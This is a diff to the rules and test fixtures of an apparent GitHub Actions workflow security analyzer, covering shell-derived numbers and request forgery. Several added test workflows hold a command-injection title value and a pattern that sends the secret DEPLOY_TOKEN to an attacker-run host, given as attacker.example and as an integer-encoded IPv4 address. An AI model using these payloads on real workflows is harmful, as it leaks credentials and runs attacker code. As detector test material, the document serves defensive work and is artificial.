@@ -419,7 +419,7 @@
       "ref": "inconclusive-kind/step-output-run",
       "kind": "inconclusive-kind",
       "id": "step-output-run",
-      "text": "the output of a step that runs a script (steps.<id>.outputs), which the script writes to $GITHUB_OUTPUT, unless the script writes the output only as literal text, shell variables to which the script assigns only literal text (on every path to the write, by assignments that the rule follows: not in a case, nor in a script that runs eval, source or trap), and ${{ }} of which no reference is one that an attacker controls or one that is inconclusive"
+      "text": "the output of a step that runs a script (steps.<id>.outputs), which the script writes to $GITHUB_OUTPUT, unless the script writes the output only as literal text, numbers that the shell makes ($?, $#, $(( ))), shell variables to which the script assigns only literal text and such numbers (on every path to the write, by assignments that the rule follows: not in a case, nor in a script that runs eval, source or trap), and ${{ }} of which no reference is one that an attacker controls or one that is inconclusive"
     },
     {
       "ref": "inconclusive-kind/step-output-local-action",
@@ -443,7 +443,7 @@
       "ref": "inconclusive-kind/job-output",
       "kind": "inconclusive-kind",
       "id": "job-output",
-      "text": "the output of another job of the workflow (needs.<id>.outputs), unless the value of the output in jobs.<id>.outputs is literal text and outputs of steps that run a script, and each of the scripts writes the output of the step only as literal text, shell variables to which the script assigns only literal text (on every path to the write, by assignments that the rule follows: not in a case, nor in a script that runs eval, source or trap), and ${{ }} of which no reference is one that an attacker controls or one that is inconclusive"
+      "text": "the output of another job of the workflow (needs.<id>.outputs), unless the value of the output in jobs.<id>.outputs is literal text and outputs of steps that run a script, and each of the scripts writes the output of the step only as literal text, numbers that the shell makes ($?, $#, $(( ))), shell variables to which the script assigns only literal text and such numbers (on every path to the write, by assignments that the rule follows: not in a case, nor in a script that runs eval, source or trap), and ${{ }} of which no reference is one that an attacker controls or one that is inconclusive"
     },
     {
       "ref": "inconclusive-kind/job-output-local-call",
@@ -18670,6 +18670,11 @@
             },
             {
               "input_kind": "workflow",
+              "name": "controlled.shell-number.yml",
+              "text": "# situation: on pull_request_target, the step s checks the title of the\n#   pull request with grep, keeps the exit status of grep in status, and\n#   writes status to the output v and one more than the length of the title\n#   to the output n; the next step writes both outputs into its run script\n#   by ${{ }}.\n# reason: $? and $(( )) give digits, after a sign for $(( )), whatever the\n#   title is\n#   (https://www.gnu.org/software/bash/manual/bash.html#Special-Parameters),\n#   so neither output holds shell code.\n# attack-value: github.event.pull_request.title = \"\\\"; echo PWNED; echo \\\"\"\n# attack-run-behavior: grep does not find the word, the outputs are v=1 and\n#   n=22, and echo prints \"1 22\".\non: pull_request_target\npermissions: {}\njobs:\n  j:\n    runs-on: ubuntu-latest\n    steps:\n      - id: s\n        env:\n          TITLE: ${{ github.event.pull_request.title }}\n        run: |\n          status=0\n          grep -q release <<< \"$TITLE\" || status=$?\n          echo \"v=$status\" >> \"$GITHUB_OUTPUT\"\n          echo \"n=$((${#TITLE} + 1))\" >> \"$GITHUB_OUTPUT\"\n      - run: echo \"${{ steps.s.outputs.v }} ${{ steps.s.outputs.n }}\"\n"
+            },
+            {
+              "input_kind": "workflow",
               "name": "controlled.status-changed.yml",
               "text": "# situation: the job runs on issues status_changed and writes\n#   github.event.label.name in a run.\n# reason: the payload of issues status_changed has the issue, the status\n#   and the changes, and no label, so github.event.label.name is empty and\n#   no value of the attacker's reaches the shell.\n# attack-value: github.event.label.name = \"\\\"; echo PWNED; echo \\\"\"\n# attack-run-behavior: the payload of issues status_changed has no label,\n#   so the expression is empty and the script is echo \"\".\non:\n  issues:\n    types: [status_changed]\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo \"${{ github.event.label.name }}\"\n"
             },
@@ -33451,7 +33456,7 @@
         },
         {
           "id": "shell-derived",
-          "text": "an attacker's value the script makes: an assignment, $( ), a function's argument ($1), standard input",
+          "text": "an attacker's value the script makes: an assignment, $( ), a function's argument ($1), standard input. So is a number that a script makes by $(( )) of an attacker's value and writes to an output, in a later step or job that puts the output at the place of the host: curl reads the number as an IPv4 address",
           "finding_kinds": [
             "request-forgery.action-input",
             "request-forgery.credential-host",
@@ -33466,6 +33471,11 @@
               "input_kind": "workflow",
               "name": "shell-derived.yml",
               "text": "# situation: on issues, a step reads the first word of the issue's title\n#   into HOST and sends a request with curl and the secret DEPLOY_TOKEN to\n#   the host HOST names.\n# reason: HOST holds the attacker's word, so the\n#   secret goes to the attacker's host.\n# cause: the rule reads an attacker's value through ${{ }} and env, not\n#   through what the script assigns.\n# attack: the attacker opens an issue titled attacker.example, the host of a\n#   server the attacker runs.\n# attack-run-behavior: curl sends the request with Authorization: Bearer and\n#   the value of DEPLOY_TOKEN to attacker.example, and the server of the\n#   attacker logs the header.\non: issues\njobs:\n  j:\n    runs-on: ubuntu-latest\n    env:\n      DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}\n      TITLE: ${{ github.event.issue.title }}\n    steps:\n      - run: |\n          read -r HOST _ <<< \"$TITLE\"\n          curl -fsS -H \"Authorization: Bearer $DEPLOY_TOKEN\" \"https://$HOST/status\"\n"
+            },
+            {
+              "input_kind": "workflow",
+              "name": "shell-derived.number.yml",
+              "text": "# situation: on issues, the step s adds 0 to the issue's title by $(( )) and\n#   writes the number to the output o, and the next step sends a request with\n#   curl and the secret DEPLOY_TOKEN to the host steps.s.outputs.o names.\n# reason: curl reads a host that is one number as an IPv4 address, so the\n#   secret goes to the address the attacker writes.\n# cause: the rule reads an output that a script writes only from numbers that\n#   the shell makes as a value that no attacker controls.\n# attack: the attacker opens an issue titled 3405803786, the number of\n#   203.0.113.10, the address of a server the attacker runs.\n# attack-run-behavior: curl sends the request with Authorization: Bearer and\n#   the value of DEPLOY_TOKEN to 203.0.113.10, and the server of the\n#   attacker logs the header.\non: issues\njobs:\n  j:\n    runs-on: ubuntu-latest\n    env:\n      DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}\n    steps:\n      - id: s\n        env:\n          TITLE: ${{ github.event.issue.title }}\n        run: echo \"o=$((TITLE + 0))\" >> \"$GITHUB_OUTPUT\"\n      - run: |\n          curl -fsS -H \"Authorization: Bearer $DEPLOY_TOKEN\" \"http://${{ steps.s.outputs.o }}/status\"\n"
             }
           ]
         },
